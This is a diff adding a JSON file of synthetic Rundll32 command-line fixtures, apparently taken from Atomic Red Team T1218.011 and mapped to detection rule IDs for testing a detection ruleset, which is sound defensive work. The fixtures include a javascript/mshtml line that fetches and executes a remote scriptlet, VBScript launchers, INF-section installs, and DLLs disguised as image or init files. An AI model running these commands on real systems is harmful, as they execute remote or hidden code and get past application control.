@@ -1,0 +1,165 @@
+{
+  "evidence_kind": "Synthetic command fixtures only; never execute these strings",
+  "source_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "notes": [
+    "PathToAtomicsFolder resolved to a synthetic user-profile lab path",
+    "CMD windir expanded to C:\\Windows; PowerShell percent notation left literal",
+    "PowerShell username substituted to Student; no native-shell interpretation executed",
+    "Only Rundll32 source command lines are represented; no copy operations, dependencies, child processes or network events executed or inferred"
+  ],
+  "cases": [
+    {
+      "test_number": 1,
+      "guid": "57ba4ce9-ee7a-4f27-9928-3c70c489b59d",
+      "subcase": 1,
+      "command_line": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\").Exec();window.close();",
+      "expected_rule_ids": [
+        "R1"
+      ]
+    },
+    {
+      "test_number": 2,
+      "guid": "638730e7-7aed-43dc-bf8c-8117f805f5bb",
+      "subcase": 1,
+      "command_line": "rundll32 vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+      "expected_rule_ids": [
+        "R1"
+      ]
+    },
+    {
+      "test_number": 3,
+      "guid": "32d1cf1b-cbc2-4c09-8d05-07ec5c83a821",
+      "subcase": 1,
+      "command_line": "rundll32 vbscript:\"\\..\\mshtml,#135 \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+      "expected_rule_ids": [
+        "R1"
+      ]
+    },
+    {
+      "test_number": 4,
+      "guid": "d91cae26-7fc1-457b-a854-34c8aad48c89",
+      "subcase": 1,
+      "command_line": "rundll32.exe advpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+      "expected_rule_ids": [
+        "R4"
+      ]
+    },
+    {
+      "test_number": 5,
+      "guid": "5e46a58e-cbf6-45ef-a289-ed7754603df9",
+      "subcase": 1,
+      "command_line": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+      "expected_rule_ids": [
+        "R4"
+      ]
+    },
+    {
+      "test_number": 6,
+      "guid": "41fa324a-3946-401e-bbdd-d7991c628125",
+      "subcase": 1,
+      "command_line": "rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+      "expected_rule_ids": [
+        "R4"
+      ]
+    },
+    {
+      "test_number": 7,
+      "guid": "71d771cd-d6b3-4f34-bc76-a63d47a10b19",
+      "subcase": 1,
+      "command_line": "rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+      "expected_rule_ids": [
+        "R4"
+      ]
+    },
+    {
+      "test_number": 8,
+      "guid": "22cfde89-befe-4e15-9753-47306b37a6e3",
+      "subcase": 1,
+      "command_line": "rundll32.exe url.dll,OpenURL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+      "expected_rule_ids": [
+        "R5"
+      ]
+    },
+    {
+      "test_number": 8,
+      "guid": "22cfde89-befe-4e15-9753-47306b37a6e3",
+      "subcase": 2,
+      "command_line": "rundll32.exe URL.dll,FileProtocolHandler \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+      "expected_rule_ids": [
+        "R5"
+      ]
+    },
+    {
+      "test_number": 9,
+      "guid": "9f5d081a-ee5a-42f9-a04e-b7bdc487e676",
+      "subcase": 1,
+      "command_line": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Windows\\System32\\notepad.exe",
+      "expected_rule_ids": [
+        "R3"
+      ]
+    },
+    {
+      "test_number": 10,
+      "guid": "ae3a8605-b26e-457c-b6b3-2702fd335bac",
+      "subcase": 1,
+      "command_line": "rundll32.exe C:\\Users\\Student\\Downloads\\calc.png, StartW",
+      "expected_rule_ids": [
+        "R1"
+      ]
+    },
+    {
+      "test_number": 11,
+      "guid": "9fd5a74b-ba89-482a-8a3e-a5feaa3697b0",
+      "subcase": 1,
+      "command_line": "rundll32.exe \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll\",#2",
+      "expected_rule_ids": [
+        "R1"
+      ]
+    },
+    {
+      "test_number": 12,
+      "guid": "e4c04b6f-c492-4782-82c7-3bf75eb8077e",
+      "subcase": 1,
+      "command_line": "rundll32.exe shell32.dll,Control_RunDLL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+      "expected_rule_ids": [
+        "R6"
+      ]
+    },
+    {
+      "test_number": 13,
+      "guid": "83a95136-a496-423c-81d3-1c6750133917",
+      "subcase": 1,
+      "command_line": "rundll32.exe desk.cpl,InstallScreenSaver not_an_scr.scr",
+      "expected_rule_ids": [
+        "R7"
+      ]
+    },
+    {
+      "test_number": 14,
+      "guid": "2d5029f0-ae20-446f-8811-e7511b58e8b6",
+      "subcase": 1,
+      "command_line": "rundll32.exe C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init,krnl",
+      "expected_rule_ids": [
+        "R1"
+      ]
+    },
+    {
+      "test_number": 15,
+      "guid": "f3ad3c5b-1db1-45c1-81bf-d3370ebab6c8",
+      "subcase": 1,
+      "command_line": "rundll32.exe url.dll,FileProtocolHandler calc.exe",
+      "expected_rule_ids": [
+        "R5"
+      ]
+    },
+    {
+      "test_number": 16,
+      "guid": "8a7f56ee-10e7-444c-a139-0109438288eb",
+      "subcase": 1,
+      "command_line": "rundll32.exe zipfldr.dll,RouteTheCall \"'%windir%\\System32\\calc.exe'\"",
+      "expected_rule_ids": [
+        "R3"
+      ]
+    }
+  ]
+}
